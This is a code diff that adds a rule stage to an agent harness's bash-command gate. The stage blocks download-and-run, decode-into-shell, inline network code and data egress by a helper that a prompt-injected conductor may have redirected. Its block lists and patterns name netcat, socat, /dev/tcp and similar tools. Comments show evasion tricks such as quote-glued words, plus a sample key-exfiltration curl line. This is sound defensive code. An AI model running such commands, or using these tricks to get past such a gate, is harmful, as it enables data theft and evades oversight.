@@ -372,6 +372,331 @@ def _bash_reason(command: str) -> str | None:
             return f"navigator {nxt} decides a run"
         if prog == "navigator" and nxt == "settings" and tokens[i + 2:i + 3] in (["set"], ["unset"]):
             return f"navigator settings {tokens[i + 2]} writes the Navigator settings document"
+    return _egress_reason(command, tokens, ends)
+
+
+# ---- gate gaps A (2026-11-11): disguised commands and egress ----
+# A prompt-injected conductor can tell a helper to download code and run it, decode or pipe hidden
+# text into a shell, run inline interpreter code that reaches the network, or send data off this
+# machine; with delegate on the allow list the gate is the floor. The four rules live in
+# _egress_reason, which _bash_reason reaches ONLY after every rule above returned None: no existing
+# outcome or reason can be weakened, reordered or pre-empted. They scan the whole command like the
+# rules above (wrappers, subshells, bash -lc '…' can't hide a word) and stay linear: fixed re.search
+# calls with plain alternations (no X[^…]*Y from a repeatable literal), one extra token pass with
+# O(1) work per token, and an opener pass (| <( $( ` $VAR and redirects) whose look-backs are bounded.
+_SHELLS = {"sh", "bash", "zsh", "dash", "ksh", "fish"}
+_INTERPS = {"node", "perl", "ruby", "php"}  # python via _PY_PROG
+_STDIN_READERS = _SHELLS | _INTERPS | {"source", "."}  # … /dev/stdin as their script
+_WRAPPERS = {"sudo", "env", "command", "exec", "nohup", "time", "nice", "timeout", "xargs", "caffeinate",
+             "stdbuf"}
+_ASSIGN = re.compile(r"^[A-Za-z_][A-Za-z0-9_]*=")
+_NUMBER = re.compile(r"^[0-9.]+[smhd]?$")  # timeout 5, nice -n 10
+_C_FLAG = re.compile(r"^-[A-Za-z]*c")  # -c -lc -ec: the script is the next argument
+# pure network or data-copy programs that never appear in this repo's dev/test/build commands
+# (0 corpus hits): any token stops, like the rules above (timeout 5 nc would pass a piece-first check)
+_EGRESS_PROGS = {"nc", "ncat", "netcat", "socat", "telnet", "ftp", "sftp", "scp", "ssh", "mail", "sendmail",
+                 "gsutil", "rclone"}
+_HTTPIE = {"http", "https", "httpie", "xh"}
+_WRITE_METHODS = {"POST", "PUT", "PATCH", "DELETE"}
+# curl's short flags are case-sensitive: -d -d@f -sd -T -Tf -F -Fx=@f write, -f is "fail" (so not
+# _HTTP_WRITE, which ignores case); -o -O -fsSLo --output save a download, -o /dev/null does not
+_CURL_WRITE = re.compile(r"^-[A-Za-z]*[dTF]")
+_CURL_OUT = re.compile(r"^(-[A-Za-z]*[oO]|--output\b|--remote-name)")
+_WGET_WRITE = re.compile(r"^--(post-data|post-file|body-data|body-file|method)\b")
+_DECODE_FLAG = re.compile(r"^(-[A-Za-z]*[dD]|--decode)")  # base64 -d -D -di --decode, openssl -d
+_XXD_REVERT = re.compile(r"^-[a-z]*r")
+_OPENSSL_B64 = {"base64", "enc", "-base64", "-a", "-A"}
+_RSYNC_REMOTE = re.compile(r"^(rsync://|[^/:\s-][^/:]*:)")  # host:path user@host:/p, not a path or flag
+_CURL_WGET = re.compile(r"(?i)\b(curl|wget)\b")
+_DEV_NET = re.compile(r"/dev/(tcp|udp)/")
+_LOCAL_HOSTS = {"localhost", "127.0.0.1", "::1", "[::1]", "0.0.0.0"}
+# curated, call-shaped markers (requests. not requests; urlopen( not open) matched on the raw command,
+# since quotes carry meaning in require('http'). HTTP clients are exempt when every literal host
+# is this machine; the others (raw sockets, mail, ftp, ssh, AppleScript shell) never are.
+_NET_HTTP = re.compile(r"urllib|http\.client|requests\.|httpx|aiohttp|urlopen\(|fetch\(|require\(['\"]https?['\"]"
+                       r"|LWP|open-uri|NSURL")
+_NET_OTHER = re.compile(r"socket\.socket|socket\.create_connection|smtplib|ftplib|websocket|paramiko"
+                        r"|require\(['\"](net|dgram)['\"]|IO::Socket|Net::|do shell script")
+_NODE_INLINE = {"-e", "--eval", "-p", "--print"}
+_PERL_INLINE = re.compile(r"^-[A-Za-z]*[eE]$")
+_XBIT = re.compile(r"^([ugoa]*[+=][rwstugo]*x|[0-7]*[1357][0-7]*)$")  # chmod +x, u+rx, 755
+# a quote or backslash run glued between two word characters (g''it, gi\t, c''url) is the one way
+# bash sees a word the quote-stripped token scan did not: those runs are removed and the glued text
+# is judged by every rule too. Other quotes stay (T='a $b' keeps its literal, single-quoted value),
+# and ='…' is a value, not glue.
+_GLUED = re.compile(r"(?<=[^\s'\"\\;&|(){}<>`$=])['\"\\]+(?=[^\s'\"\\;&|(){}<>`$])")
+_WORD = re.compile(r"[^\s;&|(){}<>`$]+")  # the same words as _SPLIT, with their offsets
+_OPENER = re.compile(r"\|\|?|<\(|>\(|\$\(|\$\{?|`|<<<?|>>?|&>")
+# T='pytest -q'; eval $T tests: a script that begins with a variable set to a literal earlier in the
+# same command was scanned as literal text already. A value holding $ ` or \ stays non-literal.
+_ASSIGNMENT = re.compile(r"(?:^|[\s;&|(])([A-Za-z_][A-Za-z0-9_]*)=")
+_LITERAL_VALUE = re.compile(r"('[^'\n]*'|\"[^\"$`\\\n]*\"|[A-Za-z0-9_./~:=,+%@-]*)(?=[\s;&|)]|$)")
+_NAME = re.compile(r"[A-Za-z_][A-Za-z0-9_]*")
+
+
+def _local_host(url: str) -> bool:
+    """True when a token holding :// names this machine. An empty host is local only for file://
+    (http://$HOST/x has no literal host: unknown, so not local)."""
+    scheme, rest = url.split("://", 1)
+    for c in "/?#":
+        rest = rest.split(c, 1)[0]
+    rest = rest.rsplit("@", 1)[-1]
+    host = (rest.split("]", 1)[0] + "]" if rest.startswith("[") else rest.split(":", 1)[0]).lower()
+    if not host:
+        return scheme.lower().endswith("file")
+    return host in _LOCAL_HOSTS or host.startswith("127.")
+
+
+def _is_wrapper(t: str) -> bool:
+    return t[0] == "-" or t.lower() in _WRAPPERS or _ASSIGN.match(t) is not None or _NUMBER.match(t) is not None
+
+
+def _program_after(tokens: list[str], w: int) -> int | None:
+    """The program a pipe or substitution feeds or runs: tokens[w:] past sudo/env/command/exec/
+    nohup/time/nice/timeout/xargs, their flags, VAR=val and timeout's seconds (bounded)."""
+    for j in range(w, min(len(tokens), w + 12)):
+        if not _is_wrapper(tokens[j]):
+            return j
+    return None
+
+
+def _prog_before(tokens: list[str], ends: list[int], w: int) -> tuple[int | None, bool]:
+    """The program whose argument tokens[w] (or the opener before it) is: back over its flags within
+    the piece, bounded. Also whether one of those flags is a -c cluster."""
+    j, cflag = w - 1, False
+    while j >= 0 and ends[j] == ends[w - 1] and w - j <= 16 and tokens[j][0] == "-":
+        cflag = cflag or _C_FLAG.match(tokens[j]) is not None
+        j -= 1
+    if j < 0 or ends[j] != ends[w - 1] or w - j > 16:
+        return None, False
+    return j, cflag
+
+
+def _leads_piece(tokens: list[str], ends: list[int], k: int) -> bool:
+    """tokens[k] is its piece's program: only wrappers, flags, VAR=val or a number before it."""
+    j = k - 1
+    while j >= 0 and ends[j] == ends[k] and k - j <= 10:
+        if not _is_wrapper(tokens[j]):
+            return False
+        j -= 1
+    return j < 0 or ends[j] != ends[k]
+
+
+def _inline_flag(tokens: list[str], k: int, end: int, ok) -> bool:
+    """tokens[k] is an interpreter: do its flags (within the piece, bounded, before any script word)
+    hold one that takes inline code? python -W ignore -c, node --eval, perl -ne."""
+    j = k + 1
+    while j < min(end, k + 10):
+        t = tokens[j]
+        if t[0] != "-":
+            return False
+        if ok(t):
+            return True
+        j += 2 if t in ("-W", "-X") else 1  # python flags that take a value
+    return False
+
+
+def _base(tok: str) -> str:
+    return tok.rsplit("/", 1)[-1] if "/" in tok else tok
+
+
+def _egress_reason(command: str, tokens: list[str], ends: list[int]) -> str | None:
+    """Gate gaps A. Reached only when every existing rule returned None (so nothing above can be
+    weakened or reordered); returns the first of G1 download-and-run, G2 decode/pipe-into-shell,
+    G3 inline network code, G4 egress. `tokens`/`ends` are the caller's (quotes removed)."""
+    # g''it push, gi\t push, c''url … | sh: bash glues the pieces into one word the token scan saw
+    # split. Judge the glued text by every rule too (it has no glued runs left, so this ends there).
+    if _GLUED.search(command) and (r := _bash_reason(_GLUED.sub("", command))):
+        return r
+    n = len(tokens)
+    cleaned = command.replace('"', " ").replace("'", " ")
+    # --- one token pass. Flags are recorded by position (sorted as built) so a program's own piece
+    # can be searched with _any_between after the pass: O(log n) each, no per-token slicing.
+    curls: list[int] = []
+    wgets: list[int] = []
+    b64s: list[int] = []
+    xxds: list[int] = []
+    openssls: list[int] = []
+    writes: list[int] = []
+    outs: list[int] = []
+    posts: list[int] = []
+    dflags: list[int] = []
+    rflags: list[int] = []
+    fetch_pieces: set[int] = set()  # ends[] of pieces holding curl/wget (a redirect or substitution after them)
+    py_pieces: set[int] = set()  # ends[] of pieces holding python (for a heredoc after them)
+    wget = decode = egress = inline = fed_shell = run = has_url = nonlocal_host = False
+    for k, tok in enumerate(tokens):
+        if tok[0] == "-":
+            if _CURL_WRITE.match(tok):
+                writes.append(k)
+            if _CURL_OUT.match(tok) and "/dev/null" not in tok and tokens[k + 1:k + 2] not in (["/dev/null"], ["-"]):
+                outs.append(k)
+            if _WGET_WRITE.match(tok):
+                posts.append(k)
+            if _DECODE_FLAG.match(tok):
+                dflags.append(k)
+            if _XXD_REVERT.match(tok):
+                rflags.append(k)
+            continue
+        if "://" in tok:
+            has_url = True
+            if not _local_host(tok):
+                nonlocal_host = True
+        pb = _base(tok)
+        if k == 0 or ends[k - 1] == k:
+            pb = pb.lower()  # the first word of a piece: macOS runs CURL and SH too
+        if tok == "/dev/stdin":
+            j, _ = _prog_before(tokens, ends, k)
+            if j is not None and (_base(tokens[j]).lower() in _STDIN_READERS or _PY_PROG.match(_base(tokens[j]).lower())):
+                fed_shell = True
+            continue
+        if pb[:6] == "python":
+            if _PY_PROG.match(pb):
+                py_pieces.add(ends[k])
+                if tokens[k + 1:k + 2] == ["-"] or _inline_flag(tokens, k, ends[k], lambda t: t == "-c"):
+                    inline = True
+            continue
+        if pb == "curl":
+            curls.append(k)
+            fetch_pieces.add(ends[k])
+        elif pb == "wget":
+            wget = True
+            wgets.append(k)
+            fetch_pieces.add(ends[k])
+        elif pb == "base64":
+            b64s.append(k)
+        elif pb == "xxd":
+            xxds.append(k)
+        elif pb == "openssl":
+            openssls.append(k)
+        elif pb == "uudecode":
+            decode = True
+        elif pb in _EGRESS_PROGS:
+            egress = True
+        elif pb == "aws" and tokens[k + 1:k + 2] in (["s3"], ["s3api"]):
+            egress = True
+        elif pb == "az" and tokens[k + 1:k + 2] == ["storage"]:
+            egress = True
+        elif pb in _HTTPIE and any(t in _WRITE_METHODS for t in tokens[k + 1:k + 4]):
+            egress = True
+        elif pb == "rsync" and any(t[0] != "-" and _RSYNC_REMOTE.match(t) for t in tokens[k + 1:min(ends[k], k + 40)]):
+            egress = True
+        elif pb == "chmod" and any(_XBIT.match(t) for t in tokens[k + 1:min(ends[k], k + 10)]):
+            run = True
+        elif pb in _SHELLS or pb in ("source", "."):
+            # sh x.sh / source x / . x with a script word (a -c script is literal and already scanned)
+            if _leads_piece(tokens, ends, k):
+                j, cflag = k + 1, False
+                while j < min(ends[k], k + 10) and tokens[j][0] == "-":
+                    cflag = cflag or _C_FLAG.match(tokens[j]) is not None
+                    j += 1
+                if not cflag and j < min(ends[k], k + 10):
+                    run = True
+        elif pb == "node" and _inline_flag(tokens, k, ends[k], lambda t: t in _NODE_INLINE):
+            inline = True
+        elif pb == "perl" and _inline_flag(tokens, k, ends[k], lambda t: _PERL_INLINE.match(t) is not None):
+            inline = True
+        elif pb in ("ruby", "osascript", "bun") and _inline_flag(tokens, k, ends[k], lambda t: t == "-e"):
+            inline = True
+        elif pb == "php" and _inline_flag(tokens, k, ends[k], lambda t: t == "-r"):
+            inline = True
+        elif pb == "deno" and tokens[k + 1:k + 2] == ["eval"]:
+            inline = True
+    download = wget or any(_any_between(outs, k + 1, ends[k]) for k in curls)
+    curl_write = bool(curls) and (_GITHUB_API_WRITE.search(command) is not None
+                                  or any(_any_between(writes, k + 1, ends[k]) for k in curls))
+    wget_write = any(_any_between(posts, k + 1, ends[k]) for k in wgets)
+    decode = (decode or any(_any_between(dflags, k + 1, ends[k]) for k in b64s)
+              or any(_any_between(rflags, k + 1, ends[k]) for k in xxds)
+              or any(_any_between(dflags, k + 1, ends[k]) and any(t in _OPENSSL_B64 for t in tokens[k + 1:min(ends[k], k + 40)])
+                     for k in openssls))
+    # --- openers: what a pipe, process/command substitution, variable, here-string or redirect feeds.
+    # A script is non-literal (the token scan never saw it) when a shell's -c argument, eval's
+    # argument or a shell's script file BEGINS with $( ` <( or $VAR; a $VAR or $( inside an
+    # otherwise literal script (the helper's `until [ $(grep -c x f) -ge 14 ]` loops) is not.
+    script_sub = dl_fed = fed_interp = fetch_sub = tick_open = False
+    starts: list[int] | None = None
+    assigns: dict[str, list[tuple[int, bool]]] | None = None
+    for m in _OPENER.finditer(cleaned):
+        t = m.group()
+        if t == "||":
+            continue
+        if starts is None:
+            starts = [w.start() for w in _WORD.finditer(cleaned)]  # aligned with tokens
+        w = bisect_left(starts, m.end())  # the first word after the opener
+        if t == "`":
+            tick_open = not tick_open
+            if not tick_open:
+                continue
+            t = "$("
+        if t == "$(" and 0 < w < n and ends[w - 1] == w and w in fetch_pieces:
+            fetch_sub = True  # curl "https://x/?d=$(cat key)": a substitution inside curl's own arguments
+        if t in ("|", ">("):
+            k = _program_after(tokens, w)
+            if k is None:
+                continue
+            p = _base(tokens[k]).lower()
+            if p in _SHELLS:
+                fed_shell = True
+            elif (p in _INTERPS or _PY_PROG.match(p)) and (ends[k] == k + 1 or tokens[k + 1] == "-"):
+                fed_interp = inline = True  # | python3 and | python3 - read stdin; | python3 -c and -m do not
+        elif t in (">", ">>", "&>"):
+            # curl … > x.sh saves a download (not 2>, >&2 or > /dev/null)
+            if w == 0 or w >= n or ends[w - 1] != w or w not in fetch_pieces or cleaned[m.end():m.end() + 1] == "&":
+                continue
+            s = m.start()
+            if t != "&>" and s >= 1 and cleaned[s - 1] == "2" and (s == 1 or cleaned[s - 2] in " \t\n;&|("):
+                continue
+            if tokens[w] not in ("/dev/null", "-"):
+                download = True
+        elif t == "<<":
+            if w > 0 and ends[w - 1] == w and w in py_pieces:
+                inline = True  # python3 - <<'EOF' / python3 x.py <<EOF
+        else:  # $( <( $ ${ <<< : only when directly after the program's flags (whitespace gap)
+            if w == 0 or cleaned[starts[w - 1] + len(tokens[w - 1]):m.start()].strip():
+                continue
+            j, cflag = _prog_before(tokens, ends, w)
+            if j is None:
+                continue
+            p = _base(tokens[j]).lower()
+            if t == "<<<":
+                if p in _SHELLS or p in ("source", "eval", "."):
+                    fed_shell = True
+                continue
+            if t == "<(":
+                ok = p in _SHELLS or p in _INTERPS or p in ("source", ".") or _PY_PROG.match(p) is not None
+            else:
+                ok = (p in _SHELLS and cflag) or p == "eval"
+            if not ok:
+                continue
+            if t in ("$", "${") and w < n and starts[w] == m.end() and (name := _NAME.match(tokens[w])):
+                if assigns is None:  # name -> offsets of its assignments and whether each is literal
+                    assigns = {}
+                    for a in _ASSIGNMENT.finditer(command):
+                        assigns.setdefault(a.group(1), []).append(
+                            (a.start(1), _LITERAL_VALUE.match(command, a.end()) is not None))
+                seen = assigns.get(name.group(0), [])
+                last = bisect_left(seen, (m.start(), False)) - 1
+                if last >= 0 and seen[last][1]:
+                    continue  # its value is a literal set earlier in this command, scanned already
+            script_sub = True
+            if t in ("$(", "<("):
+                k = _program_after(tokens, w)
+                if k is not None and _base(tokens[k]).lower() in ("curl", "wget"):
+                    dl_fed = True
+    # --- G1..G4 in that order, first hit wins
+    if (_CURL_WGET.search(command) and (fed_shell or fed_interp)) or dl_fed or (download and run):
+        return "downloads code and runs it"
+    if fed_shell or decode or script_sub:
+        return "decodes or pipes hidden text into a shell"
+    if inline and (_NET_OTHER.search(command) or (_NET_HTTP.search(command) and (nonlocal_host or not has_url))):
+        return "inline code that reaches the network"
+    if egress or _DEV_NET.search(command):
+        return "sends data off this machine to another host"
+    if (curl_write or wget_write) and (nonlocal_host or not has_url):
+        return "sends data off this machine to another host"
+    if fetch_sub and nonlocal_host:
+        return "sends data off this machine to another host"  # GET exfil: a query built at runtime
     return None
 
 
